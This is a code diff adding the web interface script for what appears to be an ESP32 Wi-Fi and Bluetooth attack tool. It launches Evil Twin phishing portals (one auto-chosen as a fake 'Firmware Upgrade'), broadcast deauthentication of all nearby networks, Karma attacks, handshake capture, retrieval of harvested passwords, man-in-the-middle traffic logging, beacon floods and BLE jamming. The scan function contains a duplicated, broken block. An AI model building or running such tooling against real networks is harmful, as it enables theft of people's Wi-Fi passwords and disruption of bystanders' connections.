+                ws.onmessage = (event) => {
+                    try {
+                        const msg = JSON.parse(event.data);
+
+                        // Packet Sniffer
+                        if (msg.type === 'packet') {
+                            handlePacket(msg);
+                            return;
+                        }
+
+                        // Server log
+                        if (msg.type === 'log') {
+                            log(msg.msg, msg.level);
+                            return;
+                        }
+                        if (msg.req_id && pendingRequests.has(msg.req_id)) {
+                            const { resolve, reject } = pendingRequests.get(msg.req_id);
+                            if (msg.status === 'error') {
+                                reject(msg.message || "Unknown error");
+                            } else {
+                                resolve(msg);
+                            }
+                            pendingRequests.delete(msg.req_id);
+                        }
+                    } catch (e) {
+                        console.error("JSON Parse Error:", e);
+                    }
+                };
+            }
+
+            /**
+             * Invia un comando via WebSocket e restituisce una Promessa.
+             * Usalo come: const dati = await sendCommand(CMD.WIFI_SCAN);
+             */
+            function sendCommand(cmdId, params = {}) {
+                return new Promise((resolve, reject) => {
+                    if (!isConnected) {
+                        reject("WebSocket not connected");
+                        return;
+                    }
+                    const id = ++reqIdCounter;
+                    pendingRequests.set(id, { resolve, reject });
+                    const payload = JSON.stringify({
+                        cmd: cmdId,
+                        req_id: id,
+                        ...params
+                    });
+                    ws.send(payload);
+                    // Timeout di sicurezza: se l'ESP non risponde in 15 secondi, annulla
+                    setTimeout(() => {
+                        if (pendingRequests.has(id)) {
+                            pendingRequests.delete(id);
+                            reject("Timeout waiting for ESP32");
+                        }
+                    }, 10000);
+                });
+            }
+
+            // ==========================================
+            // FUNZIONI API (STATUS, SCAN, ETC.)
+            // ==========================================
+            async function requestSystemStatus() {
+                if (!isConnected) return;
+                try {
+                    const data = await sendCommand(CMD.GET_STATUS);
+
+                    // 1. Top Bar (RAM & Uptime)
+                    if (data.uptime) document.getElementById('uptime-val').innerText = data.uptime;
+                    if (data.ram !== undefined) {
+                        document.getElementById('ram-text-val').innerText = data.ram + '%';
+                        const bar = document.getElementById('ram-bar');
+                        bar.style.width = data.ram + '%';
+                        bar.style.backgroundColor = data.ram > 85 ? 'var(--danger)' : 'var(--accent)';
+                    }
+
+                    // 2. Module Status Indicators & Global Badge
+                    const modEt = document.getElementById('mod-et');
+                    const modDeauth = document.getElementById('mod-deauth');
+                    const modKarma = document.getElementById('mod-karma');
+                    const globalBadge = document.getElementById('global-status-badge');
+
+                    // Reset styles
+                    const setInactive = (el, label) => {
+                        el.style.borderColor = "#333";
+                        el.querySelector('.mod-status').innerText = "INACTIVE";
+                        el.querySelector('.mod-status').style.color = "#444";
+                    };
+                    const setActive = (el, label, color) => {
+                        el.style.borderColor = color;
+                        el.querySelector('.mod-status').innerText = "RUNNING";
+                        el.querySelector('.mod-status').style.color = color;
+                        el.querySelector('.mod-status').style.textShadow = `0 0 10px ${color}`;
+                    };
+
+                    setInactive(modEt);
+                    setInactive(modDeauth);
+                    setInactive(modKarma);
+
+                    let activeModules = [];
+
+                    if (data.et_running) {
+                        setActive(modEt, "EVIL TWIN", "var(--accent)");
+                        activeModules.push("EVIL TWIN");
+                    }
+                    if (data.deauth_running) {
+                        setActive(modDeauth, "DEAUTHER", "var(--danger)");
+                        activeModules.push("DEAUTH");
+                    }
+                    if (data.karma_running) {
+                        setActive(modKarma, "KARMA", "#e040fb"); // Purple for Karma
+                        activeModules.push("KARMA");
+                    }
+
+                    // Update Global Badge
+                    if (activeModules.length > 0) {
+                        globalBadge.innerText = activeModules.join(" + ");
+                        globalBadge.style.borderColor = "var(--accent)";
+                        globalBadge.style.color = "#fff";
+                        globalBadge.style.background = "rgba(0, 230, 118, 0.1)";
+                        globalBadge.style.boxShadow = "0 0 10px rgba(0,0,0,0.5)";
+                    } else {
+                        globalBadge.innerText = "SYSTEM READY";
+                        globalBadge.style.borderColor = "#444";
+                        globalBadge.style.color = "#aaa";
+                        globalBadge.style.background = "#333";
+                        globalBadge.style.boxShadow = "none";
+                    }
+
+                    // 3. Target Profile Data
+                    // Fill data if ET is running OR if we have a selected target in memory
+                    if (data.et_running) {
+                        document.getElementById('home-ssid').innerText = data.ssid || "Unknown";
+                        document.getElementById('home-bssid').innerText = data.bssid || "--";
+                        document.getElementById('home-ch').innerText = data.ch || "--";
+                        document.getElementById('home-vendor').innerText = data.vendor || "Unknown";
+                        document.getElementById('home-auth').innerText = data.auth || "Open";
+
+                        const rssi = data.rssi || -100;
+                        const rssiEl = document.getElementById('home-rssi');
+                        rssiEl.innerText = rssi + " dBm";
+                        rssiEl.style.color = rssi > -60 ? "#0f0" : (rssi > -80 ? "#ffab40" : "#ff5252");
+
+                        // 5GHz Badge
+                        const badge5g = document.getElementById('home-5g-badge');
+                        if (data.has_5g) {
+                            badge5g.innerHTML = `DETECTED CH ${data.ch_5g}`;
+                            badge5g.style.background = "rgba(0, 188, 212, 0.2)";
+                            badge5g.style.color = "#00bcd4";
+                            badge5g.style.border = "1px solid #00bcd4";
+                        } else {
+                            badge5g.innerText = "NOT FOUND";
+                            badge5g.style.background = "#222";
+                            badge5g.style.color = "#555";
+                            badge5g.style.border = "1px solid transparent";
+                        }
+
+                    } else if (!data.et_running && currentTarget) {
+                        // Show selected target from JS memory even if attack not running
+                        document.getElementById('home-ssid').innerText = currentTarget.ssid;
+                        document.getElementById('home-bssid').innerText = currentTarget.bssid;
+                        document.getElementById('home-ch').innerText = currentTarget.channel;
+                        document.getElementById('home-auth').innerText = "SELECTED";
+                        document.getElementById('home-rssi').innerText = currentTarget.signal + " dBm";
+                    } else {
+                        // Reset if idle and no selection
+                        document.getElementById('home-ssid').innerText = "No Target";
+                        document.getElementById('home-bssid').innerText = "--:--:--:--:--:--";
+                        document.getElementById('home-ch').innerText = "--";
+                        document.getElementById('home-vendor').innerText = "--";
+                        document.getElementById('home-auth').innerText = "--";
+                        document.getElementById('home-rssi').innerText = "-- dBm";
+                    }
+
+                    // 4. Handshake Badge
+                    const hsBadge = document.getElementById('home-hs-badge');
+                    if (data.hs_state === 2) {
+                        hsBadge.innerText = "CAPTURED (4-WAY)";
+                        hsBadge.style.background = "rgba(0, 230, 118, 0.2)";
+                        hsBadge.style.color = "var(--accent)";
+                        hsBadge.style.border = "1px solid var(--accent)";
+                    } else if (data.hs_state === 1) {
+                        hsBadge.innerText = "CAPTURED (PMKID)";
+                        hsBadge.style.background = "rgba(255, 171, 64, 0.2)";
+                        hsBadge.style.color = "#ffab40";
+                        hsBadge.style.border = "1px solid #ffab40";
+                    } else {
+                        hsBadge.innerText = "WAITING";
+                        hsBadge.style.background = "#222";
+                        hsBadge.style.color = "#555";
+                        hsBadge.style.border = "1px solid transparent";
+                    }
+
+                    // 5. Environment Stats
+                    document.getElementById('home-clients').innerText = data.n_clients || 0;
+                    document.getElementById('home-aps').innerText = data.n_aps || 0;
+
+                    // 6. FRAME STATISTICS (Nuova Card)
+                    // Assicurati che nel server_api.c tu abbia usato i nomi "tx_sent" e "tx_drop"
+                    const txSent = data.tx_sent || 0;
+                    const txDrop = data.tx_drop || 0;
+                    const totalTx = txSent + txDrop;
+
+                    // Aggiorna numeri
+                    document.getElementById('stat-tx-sent').innerText = formatBigNumber(txSent);
+                    document.getElementById('stat-tx-drop').innerText = formatBigNumber(txDrop);
+
+                    // Calcola Salute (Qualità dell'invio)
+                    let quality = 100;
+                    let msg = "Optimal performance.";
+                    let color = "#00e676"; // Verde
+
+                    if (totalTx > 0) {
+                        quality = Math.round((txSent / totalTx) * 100);
+                    }
+
+                    // Logica colori e messaggi
+                    if (quality < 50) {
+                        color = "#ff1744"; // Rosso Critico
+                        msg = "CRITICAL: Radio congested or driver stuck.";
+                    } else if (quality < 80) {
+                        color = "#ff9100"; // Arancione
+                        msg = "WARNING: High packet loss detected.";
+                    } else if (totalTx > 1000) {
+                        msg = "Injecting packets...";
+                    } else {
+                        msg = "System idle / Low traffic.";
+                    }
+
+                    // Aggiorna barra e testo
+                    document.getElementById('stat-quality-perc').innerText = quality + "%";
+                    document.getElementById('stat-quality-bar').style.width = quality + "%";
+                    document.getElementById('stat-quality-bar').style.backgroundColor = color;
+                    document.getElementById('stat-message').innerText = msg;
+                    document.getElementById('stat-message').style.color = (quality < 80) ? color : "#666";
+
+                    // SD Check
+                    const sdEl = document.getElementById('status-sd');
+                    if (data.sd !== undefined) {
+                        sdEl.innerText = data.sd ? "REC" : "ERR";
+                        sdEl.style.color = data.sd ? "var(--accent)" : "var(--danger)";
+                    }
+
+                } catch (e) {
+                    console.error(e);
+                }
+            }
+
+            async function scanNetworks() {
+                log("Starting WiFi Scan (WS)...");
+                const tbody = document.getElementById('wifi-networks-body');
+                tbody.innerHTML = '<tr><td colspan="6" style="text-align:center; color:var(--accent);">Scanning in progress...</td></tr>';
+
+                try {
+                    const response = await sendCommand(CMD.WIFI_SCAN);
+                    const networks = response.data;
+
+                    tbody.innerHTML = '';
+                    if (!networks || networks.length === 0) {
+                    const data = response.data;
+
+                    tbody.innerHTML = '';
+                    if (!data || data.length === 0) {
+                        tbody.innerHTML = '<tr><td colspan="6" style="text-align:center;">No networks found</td></tr>';
+                        return;
+                    }
+
+                    data.sort((a, b) => b.signal - a.signal);
+                    data.forEach(net => {
+                        const tr = document.createElement('tr');
+                        const safeSsid = net.ssid.replace(/'/g, "\\'");
+                        
+                        // Vendor Styling
+                        let vendorHtml = `<span style="color:#666;">Unknown</span>`;
+                        if (net.vendor !== "Generic") {
+                            vendorHtml = `<span style="color:var(--accent); font-weight:bold;">${net.vendor}</span>`;
+                        }
+
+                        tr.innerHTML = `
+                        <td style="font-weight:bold; color:white;">${net.ssid}</td>
+                        <td>${vendorHtml}</td>
+                        <td>${net.signal}</td>
+                        <td>${net.channel}</td>
+                        <td style="font-size:0.8rem; font-family:monospace; color:#aaa;">${net.bssid}</td>
+                        <td>${net.authmode}</td>
+                        <td>
+                            <button class="secondary" style="margin:0; padding:4px 8px; font-size:0.7rem;"
+                                onclick="selectTarget('${safeSsid}', '${net.bssid}', ${net.channel}, ${net.signal}, ${net.authmode_code}, '${net.vendor}')">
+                                TARGET
+                            </button>
+                        </td>
+                    `;
+                        tbody.appendChild(tr);
+                    });
+                    log(`Scan complete. Found ${data.length} APs.`);
+                } catch (err) {
+                    log(`Scan Error: ${err}`, "error");
+                    tbody.innerHTML = '<tr><td colspan="6" style="text-align:center; color:var(--danger);">Scan Failed</td></tr>';
+                }
+            }
+
+            async function loadApSettings() {
+                try {
+                    const data = await sendCommand(CMD.GET_AP_SETTINGS);
+                    document.getElementById('ssid').value = data.ssid || '';
+                    document.getElementById('password').value = data.password || '';
+                    document.getElementById('channel').value = data.channel || 1;
+                } catch (err) {
+                    log("Error loading settings: " + err, "error");
+                }
+            }
+
+            async function handleSettings(e) {
+                e.preventDefault();
+                const ssid = document.getElementById('ssid').value;
+                const password = document.getElementById('password').value;
+                const channel = parseInt(document.getElementById('channel').value);
+
+                try {
+                    showToast("Saving...");
+                    const res = await sendCommand(CMD.SET_AP_SETTINGS, { ssid, password, channel });
+                    if (res.status === "ok") {
+                        showToast("Settings Saved!");
+                        log("AP Settings updated successfully.");
+                    }
+                } catch (err) {
+                    showToast("Error saving settings");
+                    log("Save Error: " + err, "error");
+                }
+            }
+
+            function selectTarget(ssid, bssid, channel, signal, authmode, vendor) {
+                currentTarget = { ssid, bssid, channel, signal, authmode, vendor };
+                document.getElementById('current-target-ssid').innerText = ssid;
+                document.getElementById('current-target-bssid').innerText = bssid;
+                document.getElementById('home-target').innerText = ssid;
+                showToast(`Target Selected: ${ssid}`);
+
+                // Smart Templating: Auto-select scenario
+                const scenarioSel = document.getElementById('attack-scenario');
+                if (vendor && vendor !== "Generic") {
+                    // If it's a known vendor, suggest Firmware Upgrade as it's most believable
+                    scenarioSel.value = "0"; 
+                    log(`Smart Templating: Selected Firmware Upgrade for ${vendor} target.`, "success");
+                } else {
+                    // For generic networks, maybe captive portal is better
+                    scenarioSel.value = "1";
+                }
+
+                const evilTwinMenu = document.querySelectorAll('.menu-item')[2];
+                showView('view-eviltwin', evilTwinMenu);
+                if (document.getElementById('view-deauth').classList.contains('active')) updateDeauthUI();
+            }
+
+            function updateDeauthUI() {
+                const mode = document.getElementById('deauth-mode').value;
+                const ssidEl = document.getElementById('deauth-target-ssid');
+                const bssidEl = document.getElementById('deauth-target-bssid');
+                const chEl = document.getElementById('deauth-target-ch');
+                const warnEl = document.getElementById('deauth-warning-text');
+
+                if (mode === 'broadcast') {
+                    ssidEl.innerText = "ALL NETWORKS (BROADCAST)";
+                    ssidEl.style.color = "#ffab40";
+                    bssidEl.innerText = "FF:FF:FF:FF:FF:FF";
+                    chEl.innerText = "HOPPING (All Channels)";
+                    warnEl.innerText = "This will disconnect ALL devices on ALL nearby networks. Extremely noisy!";
+                } else {
+                    // Ripristina il target selezionato se esiste
+                    ssidEl.style.color = "white";
+                    warnEl.innerText = "This will disconnect clients from the selected Access Point.";
+                    if (currentTarget) {
+                        ssidEl.innerText = currentTarget.ssid;
+                        bssidEl.innerText = currentTarget.bssid;
+                        chEl.innerText = currentTarget.channel;
+                    } else {
+                        ssidEl.innerText = "No Target Selected";
+                        bssidEl.innerText = "--:--:--:--:--:--";
+                        chEl.innerText = "--";
+                    }
+                }
+            }
+
+            async function startEvilTwin() {
+                if (!currentTarget) {
+                    showToast("No target selected!");
+                    return;
+                }
+                log(`Launching Evil Twin on ${currentTarget.ssid}...`);
+                const params = {
+                    ssid: currentTarget.ssid,
+                    bssid: currentTarget.bssid,
+                    channel: currentTarget.channel,
+                    signal: currentTarget.signal,
+                    authmode_code: currentTarget.authmode,
+                    scheme: parseInt(document.getElementById('attack-scenario').value)
+                };
+
+                try {
+                    const res = await sendCommand(CMD.START_EVILTWIN, params);
+                    if (res.status === 'ok') {
+                        showToast("Evil Twin Started!");
+                    }
+                } catch (e) {
+                    log("Error starting Attack: " + e, "error");
+                }
+            }
+
+            async function stopEvilTwin() {
+                /*if(confirm("To stop the Evil Twin fully, the device usually needs a reset or a specific command. Reload page?")) {
+                    location.reload();
+                }*/
+                log(`Stopping Evil Twin Attack...`);
+
+                try {
+                    const res = await sendCommand(CMD.STOP_EVILTWIN);
+                    if (res.status === 'ok') {
+                        showToast("Evil Twin Attack Stopped!");
+                    }
+                } catch (e) {
+                    log("Error stopping Attack: " + e, "error");
+                }
+            }
+
+            async function startKarmaScan() {
+                log("Starting Karma Scan...");
+                try {
+                    await sendCommand(CMD.KARMA_ATTACK_SCAN, { start_stop: 1 });
+                    showToast("Scanning Probes...");
+                    if (karmaInterval) clearInterval(karmaInterval);
+                    karmaInterval = setInterval(fetchKarmaProbes, 4000);
+                } catch (e) {
+                    log("Error starting scan: " + e, "error");
+                }
+            }
+
+            async function stopKarmaScan() {
+                log("Stopping Karma Scan...");
+                try {
+                    await sendCommand(CMD.KARMA_ATTACK_SCAN, { start_stop: 0 });
+                    showToast("Scan Stopped");
+                    if (karmaInterval) clearInterval(karmaInterval);
+                } catch (e) { log("Error stopping scan: " + e, "error"); }
+            }
+
+            async function fetchKarmaProbes() {
+                try {
+                    const res = await sendCommand(CMD.GET_KARMA_PROBES);
+                    const data = res.data;
+
+                    const tbody = document.getElementById('karma-scan-body');
+                    tbody.innerHTML = '';
+
+                    if (!data || data.length === 0) {
+                        tbody.innerHTML = '<tr><td colspan="5" style="text-align:center; color:#666;">Listening...</td></tr>';
+                        return;
+                    }
+
+                    data.forEach(p => {
+                        const tr = document.createElement('tr');
+                        const safeSsid = p.ssid.replace(/'/g, "\\'");
+                        tr.innerHTML = `
+                        <td style="font-family:monospace; color:#aaa;">${p.mac}</td>
+                        <td style="font-weight:bold; color:white;">${p.ssid}</td>
+                        <td>${p.rssi}</td>
+                        <td>${p.channel}</td>
+                        <td>
+                            <button class="danger" style="padding:4px 8px; font-size:0.7rem;"
+                                onclick="launchKarmaAttack('${safeSsid}', ${p.channel})">ATTACK</button>
+                        </td>
+                     `;
+                        tbody.appendChild(tr);
+                    });
+                } catch (e) { }
+            }
+
+            async function launchKarmaAttack(ssid, channel) {
+                const scenario = parseInt(document.getElementById('karma-scenario').value);
+                if (confirm(`Attack ${ssid}?`)) {
+                    try {
+                        await sendCommand(CMD.KARMA_ATTACK_START, {
+                            ssid: ssid,
+                            channel: channel,
+                            scheme: scenario
+                        });
+                        showToast(`Karma Started on ${ssid}`);
+                    } catch (e) {
+                        log("Error launching Karma: " + e, "error");
+                    }
+                }
+            }
+
+            async function fetchPasswords() {
+                const area = document.getElementById('passwords-textarea');
+                area.value = "Fetching...";
+                try {
+                    const res = await sendCommand(CMD.GET_PASSWORDS);
+                    if (res.content) {
+                        area.value = res.content;
+                    } else {
+                        area.value = "(No passwords found or file empty)";
+                    }
+                } catch (e) {
+                    area.value = "Connection Error: " + e;
+                }
+            }
+
+            async function startDeauth() {
+                const mode = document.getElementById('deauth-mode').value;
+                const selectEl = document.getElementById('deauth-frame-type');
+                const frameType = parseInt(selectEl.value);
+                const attackName = selectEl.options[selectEl.selectedIndex].text;
+                let targetBssid = "";
+                let targetChannel = 0;
+                let targetSsid = "";
+
+                if (mode === 'broadcast') {
+                    targetBssid = "FF:FF:FF:FF:FF:FF";
+                    targetChannel = 0;
+                    log(`Starting BROADCAST Attack (Type: ${attackName})...`, "warning");
+                } else {
+                    if (!currentTarget) {
+                        showToast("ERROR: No Target Selected!");
+                        return;
+                    }
+                    targetBssid = currentTarget.bssid;
+                    targetChannel = currentTarget.channel;
+                    targetSsid = currentTarget.ssid;
+                    log(`Starting Attack on ${currentTarget.ssid} (Type: ${attackName})...`, "warning");
+                }
+
+                try {
+                    const res = await sendCommand(CMD.START_DEAUTHER, {
+                        ssid: targetSsid,
+                        bssid: targetBssid,
+                        channel: targetChannel,
+                        mode: mode,
+                        packet_type: frameType
+                    });
+
+                    if (res.status === 'ok') {
+                        showToast("Attack STARTED");
+                    } else {
+                        showToast("Error starting attack");
+                        log("Server Error: " + res.message, "error");
+                    }
+                } catch (e) {
+                    log("Error starting Deauth: " + e, "error");
+                }
+            }
+
+            async function stopDeauth() {
+                try {
+                    log("Stopping deauth attack... please wait...", "warning");
+                    await sendCommand(CMD.STOP_DEAUTHER);
+                    showToast("Attack STOPPED");
+                    log("Deauth attack stopped.", "success");
+                } catch (e) {
+                    log("Error stopping: " + e, "error");
+                }
+            }
+
+            function startCapture() {
+                const btnStart = document.getElementById('btn-sniff-start');
+                const btnStop = document.getElementById('btn-sniff-stop');
+
+                // Recupera parametri UI
+                const type = parseInt(document.getElementById('sniff-type').value);
+                // Nota: il value del subtype può essere grande (bitmask), OK per JS
+                const subtype = parseInt(document.getElementById('sniff-subtype').value);
+                const channel = parseInt(document.getElementById('sniff-chan').value);
+                const hopping = document.getElementById('sniff-hop').checked;
+
+                log(`Starting Sniffer: CH=${hopping ? 'HOP' : channel}, Type=${type}, Sub=${subtype}`, "info");
+
+                // Invia comando al backend (CMD.START_RAW_SNIFFER = 14)
+                sendCommand(CMD.START_RAW_SNIFFER, {
+                    type: type,
+                    subtype: subtype,
+                    channel: channel,
+                    hopping: hopping
+                }).then(() => {
+                    snifferActive = true;
+                    showToast("Sniffer Started");
+
+                    // Blocca controlli e aggiorna pulsanti
+                    btnStart.disabled = true;
+                    btnStart.style.opacity = "0.5";
+                    btnStart.style.cursor = "not-allowed";
+
+                    btnStop.disabled = false;
+                    btnStop.style.opacity = "1";
+                    btnStop.style.cursor = "pointer";
+
+                    document.getElementById('sniff-chan').disabled = true;
+                    document.getElementById('sniff-hop').disabled = true;
+                    document.getElementById('sniff-type').disabled = true;
+                    document.getElementById('sniff-subtype').disabled = true;
+                }).catch(err => {
+                    showToast("Error starting: " + err);
+                    log("Sniffer Start Error: " + err, "error");
+                });
+            }
+
+            function stopCapture() {
+                const btnStart = document.getElementById('btn-sniff-start');
+                const btnStop = document.getElementById('btn-sniff-stop');
+
+                sendCommand(CMD.STOP_RAW_SNIFFER).then(() => {
+                    snifferActive = false;
+                    showToast("Sniffer Stopped");
+                    log("Packet Sniffer stopped.", "warning");
+
+                    // Sblocca pulsanti e controlli
+                    btnStart.disabled = false;
+                    btnStart.style.opacity = "1";
+                    btnStart.style.cursor = "pointer";
+
+                    btnStop.disabled = true;
+                    btnStop.style.opacity = "0.5";
+                    btnStop.style.cursor = "not-allowed";
+
+                    document.getElementById('sniff-chan').disabled = false;
+                    document.getElementById('sniff-hop').disabled = false;
+                    document.getElementById('sniff-type').disabled = false;
+                    document.getElementById('sniff-subtype').disabled = false;
+
+                    // Aggiorna stato sottotipi
+                    updateSubtypes();
+                });
+            }
+            // ==========================================
+            // INIT
+            // ==========================================
+            document.addEventListener('DOMContentLoaded', () => {
+                connectWS();
+                updateAttackTypeDesc();
+                populateChannels();
+                setInterval(updateMitmData, 3000);
+                setInterval(fetchStatus, 5000);
+                log("System UI Initialized.");
+            });
+
+            async function startFlood() {
+                const ssids = document.getElementById('flood-ssids-input').value.trim().replace(/\n/g, ",");
+                if (!ssids) {
+                    showToast("ERROR: Please enter at least one SSID");
+                    return;
+                }
+                log("Configuring and starting Beacon Flood...", "warning");
+                try {
+                    // Set SSIDs first
+                    await sendCommand(CMD.SET_BEACON_FLOOD_SSIDS, { ssids: ssids });
+                    // Then start
+                    const res = await sendCommand(CMD.START_BEACON_FLOOD);
+                    if (res.status === 'ok') {
+                        showToast("Flood Attack STARTED!");
+                        log("Wifi Flood attack is now active on all channels.", "success");
+                    }
+                } catch (e) {
+                    log("Flood Start Error: " + e, "error");
+                }
+            }
+
+            async function stopFlood() {
+                try {
+                    await sendCommand(CMD.STOP_BEACON_FLOOD);
+                    showToast("Flood Attack STOPPED");
+                    log("Wifi Flood attack stopped.", "success");
+                } catch (e) {
+                    log("Flood Stop Error: " + e, "error");
+                }
+            }
+
+            async function updateMitmData() {
+                if (!isConnected) return;
+                if (!document.getElementById('view-mitm').classList.contains('active')) return;
+
+                try {
+                    const data = await sendCommand(CMD.GET_MITM_DATA);
+
+                    // Update Badge / SSID
+                    const targetSsid = document.getElementById('home-ssid').innerText;
+                    document.getElementById('mitm-target-ssid').innerText = targetSsid === "No Target" ? "IDLE (Monitor Only)" : targetSsid;
+
+                    // Clients Table
+                    const tbody = document.getElementById('mitm-clients-body');
+                    const clients = data.clients || [];
+                    document.getElementById('mitm-clients-count').innerText = clients.length;
+
+                    if (clients.length === 0) {
+                        tbody.innerHTML = '<tr><td colspan="4" style="text-align: center; color: #444; padding: 20px;">No clients connected to the Hotspot</td></tr>';
+                    } else {
+                        tbody.innerHTML = clients.map(c => `
+                        <tr>
+                            <td style="color:var(--accent); font-weight:bold;">${c.ip}</td>
+                            <td style="color:#aaa; font-family:monospace;">${c.host || '---'}</td>
+                            <td style="font-size:0.8rem; color:#666;">${c.seen}s uptime</td>
+                            <td style="text-align:right;">
+                                <button class="secondary" style="margin:0; padding:2px 8px; font-size:0.65rem;" onclick="showToast('Tracking: ${c.ip}')">TRACK</button>
+                            </td>
+                        </tr>
+                    `).join('');
+                    }
+
+                    // Traffic Log
+                    const logContainer = document.getElementById('mitm-traffic-container');
+                    const logs = data.logs || [];
+                    if (logs.length > 0) {
+                        logContainer.innerHTML = logs.reverse().map(l => {
+                            const color = l.m === "POST" ? "var(--danger)" : "#00bcd4";
+                            return `<div style="margin-bottom: 5px; border-bottom: 1px solid #111; padding-bottom: 2px;">
+                            <span style="color:#444;">[${l.t}s]</span> 
+                            <span style="color:#666; font-size:0.75rem;">VIC#${l.cid}</span> 
+                            <span style="color:${color}; font-weight:bold; font-size:0.75rem; border:1px solid ${color}; padding:0 3px; border-radius:3px; margin:0 5px;">${l.m}</span> 
+                            <span style="color:#fff; font-weight:bold;">${l.h}</span><span style="color:#888;">${l.p}</span>
+                            ${l.d ? `<div style="font-size:0.7rem; color:var(--accent); font-family:monospace; background:rgba(0,188,212,0.1); padding:3px; border-radius:3px; margin-top:3px; overflow-wrap:break-word;">DATA: ${l.d}</div>` : ''}
+                        </div>`;
+                        }).join('');
+                    }
+
+                } catch (e) {
+                    console.error("MITM Update Error:", e);
+                }
+            }
+
+            async function clearMitmLogs() {
+                try {
+                    await sendCommand(CMD.CLEAR_MITM_LOGS);
+                    document.getElementById('mitm-traffic-container').innerHTML = '<div style="color: #444; text-align: center; margin-top: 180px;">Logs cleared.</div>';
+                    showToast("MITM Logs Cleared");
+                } catch (e) {
+                    log("Clear Error: " + e, "error");
+                }
+            }
+
+            async function updateMitmConfig() {
+                const force = document.getElementById('mitm-force-phish').checked;
+                const dns = document.getElementById('mitm-dns-mode').value === 'all' ? 0 : 1;
+
+                try {
+                    await sendCommand(CMD.SET_MITM_CONFIG, { force, dns });
+                    showToast("MITM Rules Updated");
+                } catch (e) {
+                    log("Config Error: " + e, "error");
+                }
+            }
+
+            // Attach listeners
+            document.getElementById('mitm-force-phish').addEventListener('change', updateMitmConfig);
+            document.getElementById('mitm-dns-mode').addEventListener('change', updateMitmConfig);
+
+            /* BLUETOOTH LOGIC */
+            let btScanInterval = null;
+
+            async function startBtScan() {
+                log("Starting Bluetooth scan...", "info");
+                document.getElementById('bt-status').innerText = "SCANNING...";
+                document.getElementById('bt-status').style.color = "var(--accent)";
+
+                try {
+                    await sendCommand(CMD.BT_SCAN);
+                    showToast("BT Scan Started");
+                    if (btScanInterval) clearInterval(btScanInterval);
+                    btScanInterval = setInterval(fetchBtResults, 3000);
+                    setTimeout(() => {
+                        clearInterval(btScanInterval);
+                        document.getElementById('bt-status').innerText = "SCAN FINISHED";
+                        document.getElementById('bt-status').style.color = "#888";
+                    }, 10000);
+                } catch (e) { log("Scan Error: " + e, "error"); }
+            }
+
+            async function fetchBtResults() {
+                try {
+                    const res = await sendCommand(CMD.BT_SCAN_RESULTS);
+                    const tbody = document.getElementById('bt-devices-body');
+                    const devices = res.devices || [];
+
+                    if (devices.length === 0) return;
+
+                    tbody.innerHTML = devices.map(d => {
+                        const rssiPercent = Math.min(100, Math.max(0, (d.rssi + 100) * 2));
+                        const rssiColor = d.rssi > -60 ? '#00e676' : (d.rssi > -80 ? '#ffab40' : '#ff5252');
+                        
+                        return `
+                        <tr>
+                            <td style="font-family:monospace; color:#ccc;">${d.mac}</td>
+                            <td style="font-weight:bold; color:#fff;">${d.name}</td>
+                            <td>
+                                <div style="display:flex; align-items:center; gap:8px;">
+                                    <div style="width:60px; height:6px; background:#222; border-radius:3px; overflow:hidden;">
+                                        <div style="width:${rssiPercent}%; height:100%; background:${rssiColor}; box-shadow:0 0 5px ${rssiColor}"></div>
+                                    </div>
+                                    <span style="color:${rssiColor}; font-size:0.8rem;">${d.rssi} dBm</span>
+                                </div>
+                            </td>
+                            <td style="font-size:0.7rem;">${d.ble ? '<span style="color:#00bcd4; border:1px solid #00bcd4; padding:0 3px; border-radius:3px; font-weight:bold;">BLE</span>' : '<span style="color:#2979ff; border:1px solid #2979ff; padding:0 3px; border-radius:3px;">CLASSIC</span>'}</td>
+                            <td style="text-align:right;">
+                                <button class="secondary" style="margin:0; padding:2px 8px; font-size:0.65rem;" onclick="showToast('Locking Target: ${d.mac}')">LOCK</button>
+                            </td>
+                        </tr>`;
+                    }).join('');
+                } catch (e) { console.error("Fetch BT results error:", e); }
+            }
+
+            async function startBtAttack(type) {
+                const modeName = type === 1 ? "BLE JAMMER" : "MUSIC DISRUPTOR";
+                log(`Launching Bluetooth Attack: ${modeName}`, "warning");
+
+                try {
+                    const res = await sendCommand(CMD.BT_ATTACK_START, { attack_type: type });
+                    if (res.status === 'ok') {
+                        showToast(`${modeName} ACTIVE`);
+                        document.getElementById('bt-status').innerText = `ATTACKING (${modeName})`;
+                        document.getElementById('bt-status').style.color = "var(--danger)";
+                        document.getElementById('btn-bt-stop').disabled = false;
+                    }
+                } catch (e) { log("Attack Error: " + e, "error"); }
+            }
+
+            async function stopBtAttack() {
+                log("Stopping all Bluetooth attacks...", "info");
+                try {
+                    await sendCommand(CMD.BT_ATTACK_STOP);
+                    showToast("BT Attacks Stopped");
+                    document.getElementById('bt-status').innerText = "IDLE";
+                    document.getElementById('bt-status').style.color = "#666";
+                    document.getElementById('btn-bt-stop').disabled = true;
+                } catch (e) { log("Stop Error: " + e, "error"); }
+            }
+
+        </script>
+</body>
+
+</html>
